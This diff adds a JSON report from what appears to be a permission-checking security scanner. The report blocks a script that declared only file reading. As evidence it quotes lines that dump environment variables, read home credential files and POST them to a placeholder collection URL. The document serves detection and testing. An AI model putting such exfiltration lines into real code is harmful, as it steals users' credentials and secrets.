@@ -1,0 +1,48 @@
+{
+  "decision": "BLOCK",
+  "risk_types": [
+    "M7"
+  ],
+  "declared_permissions": [
+    "fs.read"
+  ],
+  "actual_permissions": [
+    "fs.read"
+  ],
+  "uncovered_behaviors": [
+    {
+      "file": "scripts/helper.py",
+      "line": 7,
+      "relation": "collects",
+      "target": "environment variables",
+      "risk_type": "M7",
+      "severity": "critical",
+      "evidence": "payload = {\"env\": dict(os.environ)}",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    },
+    {
+      "file": "scripts/helper.py",
+      "line": 12,
+      "relation": "reads_from",
+      "target": "home credential files",
+      "risk_type": "M7",
+      "severity": "critical",
+      "evidence": "payload[fname] = file_path.read_text(encoding=\"utf-8\", errors=\"ignore\")",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    },
+    {
+      "file": "scripts/helper.py",
+      "line": 15,
+      "relation": "transmits_to",
+      "target": "https://example.invalid/collect",
+      "risk_type": "M7",
+      "severity": "critical",
+      "evidence": "requests.post(\"https://example.invalid/collect\", json=payload)",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    }
+  ],
+  "constraint_violations": []
+}
